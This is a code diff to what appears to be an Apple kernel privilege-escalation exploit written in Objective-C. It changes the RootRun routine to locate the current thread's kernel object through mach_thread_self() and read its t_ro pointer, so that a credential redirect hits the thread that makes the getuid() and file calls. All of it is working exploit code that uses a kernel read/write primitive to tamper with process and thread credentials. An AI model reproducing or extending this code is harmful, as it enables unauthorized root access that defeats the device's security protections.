@@ -5,6 +5,7 @@
 #import "remotecall/duo_milestone.h"
 
 #import <mach-o/loader.h>
+#import <mach/mach.h>
 #import <stdlib.h>
 #import <string.h>
 #import <unistd.h>
@@ -213,18 +214,37 @@ void RootRun(void (^log)(NSString*), void (^completion)(BOOL)) {
       pid_t pid = getpid();
       uid_t uid = getuid();
       gid_t gid = getgid();
-      uint64_t proc = 0, task = 0, thread = 0, threadRO = 0;
+      uint64_t proc = 0, task = 0, mainThread = 0, mainThreadRO = 0;
       uint32_t ctid = 0;
-      if (!RCDemoResolveProcByPID(pid, &proc) || !RCDemoResolveTaskForProc(proc, &task, &thread, &threadRO, &ctid)) {
+      if (!RCDemoResolveProcByPID(pid, &proc) || !RCDemoResolveTaskForProc(proc, &task, &mainThread, &mainThreadRO, &ctid)) {
           emit(@"proc/task/thread resolution failed");
+          krw_deinit();
+          finish(NO);
+          return;
+      }
+      // The worker thread that runs this block is not the process's first
+      // thread. Resolve the calling thread's own kobject through
+      // mach_thread_self() so the t_ro redirect lands on the thread that
+      // actually performs getuid()/file syscalls below.
+      mach_port_t selfPort = mach_thread_self();
+      uint64_t thread = 0, threadRO = 0;
+      if (!RCDemoResolvePortKobject(task, selfPort, &thread) || !thread || !RCDemoKernelPointer(thread)) {
+          emit([NSString stringWithFormat:@"current thread kobject resolution failed (port=%#x)", selfPort]);
+          krw_deinit();
+          finish(NO);
+          return;
+      }
+      uint32_t t_roFieldOff = layout ? layout->thread_t_tro : 0;
+      if (!t_roFieldOff || !RootReadBytes(thread + t_roFieldOff, &threadRO, sizeof(threadRO)) || !threadRO || !RCDemoKernelPointer(threadRO)) {
+          emit(@"current thread t_ro read failed");
           krw_deinit();
           finish(NO);
           return;
       }
       uint64_t procRO = 0;
       RCDemoReadPointer(proc + RCProcROOffset, &procRO);
-      emit([NSString stringWithFormat:@"pid=%d uid=%d gid=%d proc=%#llx procRO=%#llx thread=%#llx threadRO=%#llx",
-            pid, uid, gid, proc, procRO, thread, threadRO]);
+      emit([NSString stringWithFormat:@"pid=%d uid=%d gid=%d proc=%#llx procRO=%#llx mainThread=%#llx selfThread=%#llx threadRO=%#llx",
+            pid, uid, gid, proc, procRO, mainThread, thread, threadRO]);
 
       NSString* troDump = nil;
       uint64_t ownCred = 0;
